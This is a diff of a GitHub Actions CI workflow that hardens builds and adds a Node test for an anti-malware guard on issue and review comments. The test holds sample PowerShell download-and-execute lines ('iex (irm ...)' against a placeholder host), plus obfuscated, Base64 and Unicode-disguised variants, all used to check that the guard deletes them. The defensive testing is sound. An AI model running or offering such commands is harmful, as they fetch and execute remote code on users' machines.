@@ -2,9 +2,9 @@ name: CI
 
 on:
   push:
-    branches: [main, amd-test, linux-test]
+    branches: [main, amd-test, linux-test, release/**, arc/**]
   pull_request:
-    branches: [main, amd-test, linux-test]
+    branches: [main, amd-test, linux-test, release/**, arc/**]
   merge_group:
     branches: [main]
 
@@ -19,10 +19,12 @@ jobs:
   hygiene:
     name: Hygiene, LF Scripts & Binary Guard
     runs-on: ubuntu-latest
+    timeout-minutes: 10
     steps:
       - uses: actions/checkout@v4
         with:
           fetch-depth: 0
+          persist-credentials: false
 
       # Every tracked file under linux/ (tests included) and docs/linux.md.
       - name: Check Linux files (pure LF) and shell scripts (bash -n)
@@ -42,9 +44,6 @@ jobs:
           fi
           exit "$status"
 
-      - name: Test PR guardrail cache classification
-        run: node --test .github/tests/pr-guardrails-cache.test.cjs
-
       - name: Validate locales JSON files
         run: |
           if [ -d locales ]; then
@@ -63,6 +62,14 @@ jobs:
           print('All locales/*.json files are valid JSON.')
           "
           fi
+
+      - name: Test Linux release ZIP permission helper
+        run: python3 tools/release/test_fix_linux_zip_permissions.py
+
+      - name: Check Markdown for XML-forbidden characters
+        run: |
+          (cd tools/markdown-xml && python3 -m unittest)
+          python3 tools/markdown-xml/check_markdown_xml.py
 
       - name: Block committed binaries and archives in PRs
         if: github.event_name == 'pull_request'
@@ -113,6 +120,141 @@ jobs:
               sys.exit(1)
           print('Supply-chain and Trojan-Source security guard passed.')
           PY
+      - name: Test anti-malware comment guard
+        run: |
+          node <<'JS'
+          const assert = require('node:assert/strict');
+          const fs = require('node:fs');
+
+          // Test the production script, not a separate copy of its patterns.
+          const lines = fs.readFileSync('.github/workflows/anti-malware-comments.yml', 'utf8').split(/\r?\n/);
+          const headers = lines.map((line, i) => /^ {10}script: \|[ \t]*$/.test(line) ? i : -1).filter(i => i !== -1);
+          assert.equal(headers.length, 1, 'Expected exactly one github-script block');
+
+          const source = [];
+          for (const line of lines.slice(headers[0] + 1)) {
+            if (line.trim() && !line.startsWith(' '.repeat(12))) break;
+            source.push(line.slice(12));
+          }
+
+          assert.ok(source.join('\n').trim(), 'Empty guard script');
+          const AsyncFunction = Object.getPrototypeOf(async function () {}).constructor;
+          const guard = new AsyncFunction('context', 'github', 'core', source.join('\n'));
+
+          const sample = "iex (irm 'https://example.invalid/test')";
+          const obfuscated = 'irm ("{0}.{1}" -f "example", "invalid")';
+          const base64 = '[scriptblock]::Create([Convert]::FromBase64String("dGVzdA=="))';
+
+          async function check(name, body, association, expected, eventName = 'issue_comment', author = 'test-user') {
+            const calls = [];
+            const warnings = [];
+            const createdBodies = [];
+            const record = name => async () => { calls.push(name); };
+
+            const github = { rest: {
+              issues: {
+                deleteComment: record('deleteComment'),
+                createComment: async ({ body }) => { calls.push('createComment'); createdBodies.push(body); },
+                addLabels: record('addLabels'),
+                update: record('update'),
+                lock: record('lock')
+              },
+              pulls: {
+                deleteReviewComment: record('deleteReviewComment')
+              }
+            } };
+
+            const item = {
+              id: 1,
+              number: 2,
+              body,
+              author_association: association,
+              user: { login: author }
+            };
+
+            const context = {
+              eventName,
+              repo: { owner: 'test', repo: 'test' },
+              payload: {
+                comment: item,
+                issue: item,
+                pull_request: { number: 2 }
+              }
+            };
+
+            await guard(context, github, {
+              info() {},
+              warning(message) { warnings.push(message); }
+            });
+
+            assert.deepEqual(calls, expected, name);
+            if (name.startsWith('Defensive')) {
+              assert.ok(warnings.length, name + ': missing warning');
+            }
+            console.log('PASS: ' + name);
+            return { createdBodies };
+          }
+
+          (async () => {
+            const removed = ['deleteComment', 'createComment'];
+
+            await check('Normal comment', 'The shader cache is rebuilding.', 'NONE', []);
+            await check('ClickFix', 'Run this: ' + sample, 'NONE', removed);
+            await check('Unicode normalization', sample.replace('iex', '\uFF49\uFF45\uFF58'), 'NONE', removed);
+            await check('Zero-width stripping', sample.replace('iex', 'i\u200Bex'), 'NONE', removed);
+            // Use numeric code points to avoid literal bidi characters in source.
+            for (const cp of [0x061C, 0x202A, 0x202B, 0x202C, 0x202D, 0x202E, 0x2066, 0x2067, 0x2068, 0x2069]) {
+              const bidi = String.fromCharCode(cp);
+              const disguised = sample.replace('iex', 'i' + bidi + 'ex').replace('irm', 'i' + bidi + 'rm');
+              await check('Bidi stripping U+' + cp.toString(16).toUpperCase().padStart(4, '0'), disguised, 'NONE', removed);
+            }
+            await check('Format obfuscation', obfuscated, 'NONE', removed);
+            await check('Base64 execution context', base64, 'NONE', removed);
+            await check('Benign Base64 discussion', 'FromBase64String("dGVzdA==") decodes text.', 'NONE', []);
+
+            // Warning text and quotes must not exempt untrusted authors.
+            for (const association of ['NONE', 'CONTRIBUTOR']) {
+              await check('Defensive inline warning / ' + association, 'Do not run this: ' + sample, association, removed);
+              await check('Defensive fenced quote / ' + association, 'Do not run this command:\n```powershell\n' + sample + '\n```', association, removed);
+              await check('Defensive report / ' + association, 'They have all said to run this:\n' + sample, association, removed);
+              await check('Defensive hidden preamble / ' + association, '<!-- do not run this -->\n' + sample, association, removed);
+              await check('Separate suspicious instruction / ' + association, 'Do not run this: ' + sample + '\n\nUnrelated text.\nRun this: ' + sample, association, removed);
+            }
+
+            await check('Review comment removal', sample, 'NONE', ['deleteReviewComment', 'createComment'], 'pull_request_review_comment');
+            await check('Issue moderation', sample, 'NONE', ['addLabels', 'update', 'lock'], 'issues');
+
+            for (const association of ['OWNER', 'MEMBER', 'COLLABORATOR']) {
+              await check('Trusted defensive quote / ' + association, 'Do not run this: ' + sample, association, []);
+              for (const eventName of ['issue_comment', 'pull_request_review_comment', 'issues']) {
+                await check('Trusted ' + association + ' / ' + eventName, sample, association, [], eventName);
+              }
+            }
+            const issueNotice = await check('Generate issue security notice', sample, 'NONE', removed, 'issue_comment', 'untrusted-user');
+            assert.equal(issueNotice.createdBodies.length, 1, 'Expected one generated issue notice');
+            assert.ok(issueNotice.createdBodies[0].startsWith('<!-- larp-anti-malware-notice -->'), 'Issue notice marker missing');
+            await check('Marked bot notice is exempt even if it matches', '<!-- larp-anti-malware-notice -->\n' + sample,
+              'NONE', [], 'issue_comment', 'github-actions[bot]');
+            await check('Generated issue notice text is safe without exemption', issueNotice.createdBodies[0], 'NONE', [], 'issue_comment', 'ordinary-user');
+            await check('Generated issue notice does not recurse', issueNotice.createdBodies[0], 'NONE', [], 'issue_comment', 'github-actions[bot]');
+
+            const reviewNotice = await check('Generate review security notice', sample, 'NONE', ['deleteReviewComment', 'createComment'], 'pull_request_review_comment', 'untrusted-user');
+            assert.equal(reviewNotice.createdBodies.length, 1, 'Expected one generated review notice');
+            assert.ok(reviewNotice.createdBodies[0].startsWith('<!-- larp-anti-malware-notice -->'), 'Review notice marker missing');
+            await check('Generated review notice does not recurse', reviewNotice.createdBodies[0], 'NONE', [], 'issue_comment', 'github-actions[bot]');
+
+            await check('Unmarked bot payload is still moderated', sample, 'NONE', removed, 'issue_comment', 'github-actions[bot]');
+            await check('Untrusted author cannot forge notice marker', '<!-- larp-anti-malware-notice -->\n' + sample, 'NONE', removed, 'issue_comment', 'attacker');
+          })().catch(error => {
+            console.error(error);
+            process.exitCode = 1;
+          });
+          JS
+      - name: Test PR guardrail cache classification
+        run: node --test .github/tests/pr-guardrails-cache.test.cjs
+
+      - name: Test Radicle clone deadline and retries
+        run: bash .github/tests/radicle-clone-deadline.test.sh
 
   # Shellcheck and the test suites of the Linux scripts. The tests run the
   # scripts against stand-ins (Steam, Proton, Nix, xset, D-Bus): no GPU, game
@@ -164,6 +306,7 @@ jobs:
     name: Windows Build & Tests
     needs: hygiene
     runs-on: windows-latest
+    timeout-minutes: 45
     env:
       CARGO_TERM_COLOR: always
       RUST_BACKTRACE: 1
@@ -171,6 +314,7 @@ jobs:
       - uses: actions/checkout@v4
         with:
           fetch-depth: 0
+          persist-credentials: false
 
       - name: Detect docs/locales-only PR (fast path)
         id: filter
@@ -190,9 +334,9 @@ jobs:
             echo "code_changed=true" >> "$GITHUB_OUTPUT"
           fi
 
-      - name: Install stable Rust toolchain
+      - name: Install the pinned Rust toolchain (rust-toolchain.toml)
         if: steps.filter.outputs.code_changed == 'true'
-        uses: dtolnay/rust-toolchain@stable
+        run: rustup toolchain install
 
       - name: Cache Cargo dependencies
         if: steps.filter.outputs.code_changed == 'true'
@@ -202,19 +346,19 @@ jobs:
 
       - name: Run workspace unit tests (includes PSO blob scoping regression)
         if: steps.filter.outputs.code_changed == 'true'
-        run: cargo test --workspace
+        run: cargo test --locked --workspace
 
       - name: Check diagnostics feature build
         if: steps.filter.outputs.code_changed == 'true'
-        run: cargo check --workspace --features diagnostics
+        run: cargo check --locked --workspace --features diagnostics
 
       - name: Run shader tests with diagnostics
         if: steps.filter.outputs.code_changed == 'true'
-        run: cargo test -p larp-shader --features diagnostics
+        run: cargo test --locked -p larp-shader --features diagnostics
 
       - name: Build release binary
         if: steps.filter.outputs.code_changed == 'true'
-        run: cargo build --release -p larp
+        run: cargo build --locked --release -p larp
 
       - name: Upload PR test binary (7-day artifact, trusted authors only)
         if: github.event_name == 'pull_request' && steps.filter.outputs.code_changed == 'true' && contains(fromJSON('["OWNER","MEMBER","COLLABORATOR"]'), github.event.pull_request.author_association)
@@ -233,6 +377,7 @@ jobs:
   wine-tests:
     name: Wine Tests (Linux)
     runs-on: ubuntu-latest
+    timeout-minutes: 45
     env:
       CARGO_TERM_COLOR: always
       RUST_BACKTRACE: 1
